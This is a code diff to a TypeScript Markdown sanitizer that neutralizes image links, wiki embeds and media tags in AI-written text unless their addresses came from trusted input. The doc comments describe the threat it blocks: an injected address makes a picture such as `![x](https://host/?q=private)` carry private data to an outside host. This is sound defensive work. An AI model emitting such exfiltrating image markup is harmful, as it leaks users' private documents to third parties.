@@ -166,23 +166,66 @@ export function neutralizeAiMarkdown(text: string, options: { topicCard?: boolea
 
 /** A tag that loads a picture, sound, video or page; kept only when the very same tag is in the material the program gave. */
 const MEDIA_TAG = /<(?:img|picture|source|video|audio|iframe|frame|embed|object|svg|link)\b[^>]*>/gi;
-/** One inline image, `![alt](dest "title")`, read from the `!`: the destination in angle brackets or one run (one level of parentheses). */
+/**
+ * One inline image, `![alt](dest "title")`, read from the `!`. Alt and title hold no backslash, backtick, `<` or bracket (a
+ * parser may end them elsewhere than this one): such an image is not read as one, so it is never kept.
+ */
 const INLINE_IMAGE =
-  /!\[[^\]\n[]{0,500}\]\(\s*(<[^>\n]{1,1000}>|(?:[^()\s]|\([^()\s]*\))+)(?:\s+(?:"[^"\n]*"|'[^'\n]*'))?\s*\)/y;
+  /!\[([^\]\n[\\`<]{0,500})\]\(\s*(<[^>\n]{1,1000}>|(?:[^()\s]|\([^()\s]*\))+)(?:\s+(?:"[^"\n\\`<]*"|'[^'\n\\`<]*'))?\s*\)/y;
+/** Any `![`, with the backslashes before it (the wiki-embed case is decided by the guard itself). */
+const ANY_IMAGE_START = /(\\*)!\[/g;
+/** A complete `![[target]]` embed. */
+const WIKI_AT = /!\[\[[^\]\n]*\]\]/y;
+/** A character that a parser may read as something else inside an address (escape, code span, tag, entity). */
+const AMBIGUOUS = /[\\`<]|&(?:#\w+|\w+);/;
+
+/** The clean inline image that starts at `at` (a `!`): its text and its address without `<>`; null when it is not one. */
+function inlineImageAt(text: string, at: number): { construct: string; address: string } | null {
+  INLINE_IMAGE.lastIndex = at;
+  const image = INLINE_IMAGE.exec(text);
+  if (!image) return null;
+  const address = image[2].replace(/^<(.*)>$/s, "$1").trim();
+  return AMBIGUOUS.test(address) ? null : { construct: image[0], address };
+}
+
+/** True when `part` is in `text` at a place a backslash does not escape (an escaped `\![x](u)` is not the live `![x](u)`). */
+function hasLive(text: string, part: string): boolean {
+  for (let at = text.indexOf(part); at >= 0; at = text.indexOf(part, at + 1)) {
+    let slashes = 0;
+    while (text[at - 1 - slashes] === "\\") slashes++;
+    if (slashes % 2 === 0) return true;
+  }
+  return false;
+}
 
 /**
- * What the program itself gave an AI run to read (the card's own text, the user's words, the original documents, the addresses
- * its search returned), as the set `guardGivenMedia` trusts: every web address in the texts (and the Wikimedia thumbnail form of
- * each) and every picture or embed tag in them, verbatim. Never pass text a model wrote (a reply, condensed findings): an
- * injected address would be laundered into "given".
+ * What the program itself gave an AI run to read, as the set `guardGivenMedia` trusts. `typed` is text the user wrote (their
+ * words, the task, the addresses a search returned): every web address in it counts. `notes` is text an AI may have written
+ * (a card's note, a reference document, a chat file): an address counts only where it is already a live picture there, so a
+ * picture an earlier run wrote as text (`\![x](url)`) or a plain link is never promoted back. A Wikimedia thumbnail form of
+ * each address and every picture tag written as such are in the set too. Never pass text a model wrote in this run (a reply,
+ * condensed findings).
  */
-export function mediaGiven(texts: readonly (string | undefined)[]): Set<string> {
+export function mediaGiven(
+  typed: readonly (string | undefined)[],
+  notes: readonly (string | undefined)[] = []
+): Set<string> {
   const given = new Set<string>();
-  for (const text of texts) {
+  const add = (url: string): void => {
+    given.add(url);
+    given.add(wikimediaThumbnail(url));
+  };
+  for (const text of typed) {
     if (!text) continue;
-    for (const url of webUrlsIn(text)) {
-      given.add(url);
-      given.add(wikimediaThumbnail(url));
+    for (const url of webUrlsIn(text)) add(url);
+    for (const tag of text.match(MEDIA_TAG) ?? []) given.add(tag);
+  }
+  for (const text of notes) {
+    if (!text) continue;
+    for (const match of text.matchAll(ANY_IMAGE_START)) {
+      if (match[1].length % 2) continue;
+      const image = inlineImageAt(text, (match.index ?? 0) + match[1].length);
+      if (image) add(image.address);
     }
     for (const tag of text.match(MEDIA_TAG) ?? []) given.add(tag);
   }
@@ -211,28 +254,38 @@ const vaultAddress = (address: string): boolean => !/[:\\]|&[#\w]+;|^\s*(?:\/\/|
 
 /**
  * AI Markdown that may load a picture when Obsidian shows it can carry text to a host the page's author reads
- * (`![x](https://host/?q=private)`). In a run that held private documents, a web picture stays a picture only when its exact
- * address is in `given`, or it is a YouTube address, or it is a plain `https://upload.wikimedia.org/` path; a vault picture stays.
- * Every other `![` is written `\![` (so a reference-style, multi-line or entity-encoded one loads nothing), a web wiki embed
- * becomes a link, and a loading HTML tag (`<img …>`) that is not in `given` verbatim gets a zero-width space after its `<`.
- * `old`, when set, is the text an edit starts from: a picture or tag written there already is left alone.
+ * (`![x](https://host/?q=private)`). In a run that held private documents, a web picture stays a picture only when it is a
+ * clean inline image (see INLINE_IMAGE) and its exact address is in `given`, or it is a YouTube address, or a plain
+ * `https://upload.wikimedia.org/` path; a vault picture stays. Every other `![` (also a reference-style, multi-line, `![[a] b](…)`
+ * or entity-encoded one) is written `\![`, a web wiki embed becomes a link, and a loading HTML tag (`<img …>`) that is not in
+ * `given` verbatim gets a zero-width space after its `<`. `old`, when set, is the text an edit starts from: a live picture, embed
+ * or tag written there already (and, for a form this parser does not read, its whole paragraph and every definition line) stays.
  */
 export function guardGivenMedia(text: string, given: ReadonlySet<string>, old?: string): string {
-  const allowed = (address: string): boolean => {
-    const bare = address.trim().replace(/^<(.*)>$/s, "$1");
-    return vaultAddress(bare) || given.has(bare) || youtubeVideoId(bare) !== null || plainWikimedia(bare);
-  };
-  const guarded = text
+  const allowed = (address: string): boolean =>
+    vaultAddress(address) || given.has(address) || youtubeVideoId(address) !== null || plainWikimedia(address);
+  return text
     .replace(WIKI_EMBED, (match, inner: string) => {
       const [target, ...alias] = inner.split("|");
-      return /:|^\s*\/\//.test(target) ? `[${alias.join("|") || target.trim()}](${target.trim()})` : match;
+      return /:|^\s*\/\//.test(target) && !(old && hasLive(old, match))
+        ? `[${alias.join("|") || target.trim()}](${target.trim()})`
+        : match;
     })
-    .replace(IMAGE_START, (match, slashes: string, at: number, whole: string) => {
+    .replace(ANY_IMAGE_START, (match, slashes: string, at: number, whole: string) => {
       if (slashes.length % 2) return match;
-      INLINE_IMAGE.lastIndex = at + slashes.length;
-      const image = INLINE_IMAGE.exec(whole);
-      return image && (allowed(image[1]) || old?.includes(image[0])) ? match : `${slashes}\\![`;
+      const start = at + slashes.length;
+      WIKI_AT.lastIndex = start;
+      const embed = WIKI_AT.exec(whole);
+      if (embed && !/[([]/.test(whole[start + embed[0].length] ?? "")) return match;
+      const image = inlineImageAt(whole, start);
+      let keep: boolean;
+      if (image) keep = allowed(image.address) || (!!old && hasLive(old, image.construct));
+      else {
+        const rest = whole.slice(start).split(/\n\s*\n/)[0];
+        const definitions = whole.match(/^ {0,3}\[[^\]\n]+\]:.*$/gm) ?? [];
+        keep = !!old && hasLive(old, rest) && definitions.every(line => old.includes(line));
+      }
+      return keep ? match : `${slashes}\\![`;
     })
     .replace(MEDIA_TAG, tag => (given.has(tag) || old?.includes(tag) ? tag : `<\u200b${tag.slice(1)}`));
-  return guarded;
 }
